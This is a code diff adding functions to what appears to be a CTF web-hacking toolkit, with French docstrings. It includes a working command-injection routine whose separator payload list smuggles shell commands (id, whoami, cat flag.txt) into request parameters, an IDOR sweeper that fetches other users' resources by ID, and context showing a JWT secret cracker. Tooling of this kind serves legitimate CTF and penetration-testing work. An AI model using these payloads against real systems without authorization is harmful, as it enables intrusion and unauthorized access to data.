@@ -13,6 +13,7 @@ import hashlib
 import hmac
 import json
 import re
+import secrets
 import string
 import time
 from dataclasses import dataclass, field
@@ -528,3 +529,89 @@ def jwt_crack_hs256(token: str, wordlist_path: str, max_candidates: int = 200_00
             if b64url(sig) == target_sig:
                 return {"found": True, "secret": secret, "tried": tried}
     return {"found": False, "tried": tried}
+
+
+_CMDI_SEPARATORS = ["; {cmd}", "| {cmd}", "|| {cmd}", "&& {cmd}", "`{cmd}`", "$({cmd})", "\n{cmd}"]
+_CMDI_RECON_CMDS = ["id", "whoami", "pwd", "cat flag.txt", "cat flag", "cat /flag.txt", "ls -la"]
+
+
+async def cmdi_auto_detect(
+    *, url_template: str, method: str, data_template: str | None,
+    headers: dict | None, cookie: str | None, base_value: str = "",
+    via_caido: bool = False, request_timeout: float = 10.0,
+) -> dict:
+    """Injection de commande à sortie reflétée (pas que time-based aveugle) :
+    place un marqueur unique derrière chaque séparateur courant (; | || &&
+    backticks $()), et si la sortie d'un echo apparaît dans la réponse,
+    enchaîne direct quelques commandes de reconnaissance utiles (id, whoami,
+    cat flag...) -- sans que l'utilisateur ait à deviner le séparateur ni à
+    relancer une requête par commande à la main."""
+    marker = "ctftk" + secrets.token_hex(4)
+    attempts = []
+    async with make_client(via_caido, timeout=request_timeout) as client:
+        for sep in _CMDI_SEPARATORS:
+            payload = base_value + sep.format(cmd=f"echo {marker}")
+            url = url_template.replace("{PAYLOAD}", payload)
+            data = data_template.replace("{PAYLOAD}", payload) if data_template else None
+            resp, _, err = await send_request(client, url, method, data, headers, cookie, request_timeout)
+            found = marker in resp.text if resp is not None else False
+            attempts.append({"separator": sep, "marker_found": found,
+                              "status": resp.status_code if resp else None, "error": err})
+            if found:
+                recon = []
+                for cmd in _CMDI_RECON_CMDS:
+                    p = base_value + sep.format(cmd=cmd)
+                    u = url_template.replace("{PAYLOAD}", p)
+                    d = data_template.replace("{PAYLOAD}", p) if data_template else None
+                    r, _, _ = await send_request(client, u, method, d, headers, cookie, request_timeout)
+                    if r is not None:
+                        found_hints = find_flag_hints(r.text)
+                        recon.append({"cmd": cmd, "status": r.status_code, "output_excerpt": r.text[:500],
+                                      "flags": found_hints["flags"], "hints": found_hints["hints"]})
+                return {
+                    "verdict": f"Injection confirmée avec le séparateur {sep!r} (marqueur retrouvé dans la réponse).",
+                    "separator": sep, "marker": marker, "attempts": attempts, "recon": recon,
+                }
+    return {
+        "verdict": "Aucun séparateur courant ne fait ressortir le marqueur dans la réponse -- la sortie de "
+                   "commande n'est peut-être pas reflétée directement : essaie le test time-based (aveugle) "
+                   "dans la carte \"Autres injections\" à la place.",
+        "separator": None, "marker": marker, "attempts": attempts, "recon": [],
+    }
+
+
+async def idor_sweep(
+    url_template: str, ids: list[str], cookie: str | None = None, via_caido: bool = False,
+) -> dict:
+    """Essaie chaque ID d'une liste à la place de {ID} dans l'URL (accès à
+    la ressource d'un autre utilisateur sans y être autorisé) -- compare
+    chaque réponse à celle du premier ID pour repérer celles qui diffèrent
+    vraiment (contenu propre à cet ID) plutôt que de juste lister des 200
+    partout, ce qui n'indique rien par soi-même."""
+    async with make_client(via_caido) as client:
+        results = []
+        ref_len = None
+        for i in ids:
+            url = url_template.replace("{ID}", str(i))
+            resp, _, err = await send_request(client, url, "GET", None, None, cookie)
+            if resp is None:
+                results.append({"id": i, "error": err})
+                continue
+            found = find_flag_hints(resp.text)
+            length = len(resp.text)
+            if ref_len is None:
+                ref_len = length
+            results.append({
+                "id": i, "status": resp.status_code, "length": length,
+                "differs_from_first": length != ref_len,
+                "flags": found["flags"], "hints": found["hints"],
+            })
+
+    hits = [r for r in results if r.get("flags") or r.get("hints")]
+    if hits:
+        verdict = f"{len(hits)} ID avec un indice/flag trouvé -- regarde `hits`."
+    elif any(r.get("differs_from_first") for r in results):
+        verdict = "Certains ID donnent une réponse de longueur différente -- probable accès à des données distinctes, regarde `results`."
+    else:
+        verdict = "Tous les ID testés renvoient une réponse de même longueur -- soit aucun n'est accessible, soit la page ne change pas assez pour qu'on le voie à l'oeil (vérifie à la main)."
+    return {"verdict": verdict, "hits": hits, "results": results}
